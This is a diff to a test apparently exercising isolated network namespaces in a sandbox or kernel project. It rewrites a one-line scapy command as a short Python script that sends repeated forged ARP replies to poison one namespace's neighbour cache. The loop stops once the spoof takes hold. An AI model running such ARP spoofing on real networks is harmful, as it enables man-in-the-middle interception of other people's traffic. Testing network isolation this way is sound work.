@@ -54,8 +54,19 @@ describe("S2: bare network namespaces in unkernel", { timeout: 1_200_000 }, () =
       "sleep 2",
       "amac=$(ip netns exec hosta cat /sys/class/net/eth0/address)",
       "mmac=$(ip netns exec hostm cat /sys/class/net/eth0/address)",
-      `ip netns exec hostm python3 -c "from scapy.all import Ether, ARP, sendp; sendp(Ether(src='$mmac', dst='$amac')/ARP(op=2, psrc='10.9.0.6', hwsrc='$mmac', pdst='10.9.0.5', hwdst='$amac'), iface='eth0', verbose=0)"`,
-      "sleep 1",
+      // Resend like a real poisoner: B's own ARP traffic for A (its probe a few seconds
+      // after the ping) can overwrite one spoofed reply on a slow runner.
+      "cat > /tmp/s2-arp.py <<'PY'",
+      "import subprocess, sys, time",
+      "from scapy.all import Ether, ARP, sendp",
+      "amac, mmac = sys.argv[1], sys.argv[2]",
+      "p = Ether(src=mmac, dst=amac)/ARP(op=2, psrc='10.9.0.6', hwsrc=mmac, pdst='10.9.0.5', hwdst=amac)",
+      "for _ in range(6):",
+      "    sendp(p, iface='eth0', verbose=0)",
+      "    time.sleep(1)",
+      "    if mmac in subprocess.run(['ip', '-n', 'hosta', 'neigh', 'show', '10.9.0.6'], capture_output=True, text=True).stdout: break",
+      "PY",
+      'ip netns exec hostm python3 /tmp/s2-arp.py "$amac" "$mmac"',
       'echo "M=$mmac"',
       "ip -n hosta neigh show 10.9.0.6",
     ].join("\n"), { timeoutMs: 180_000 });
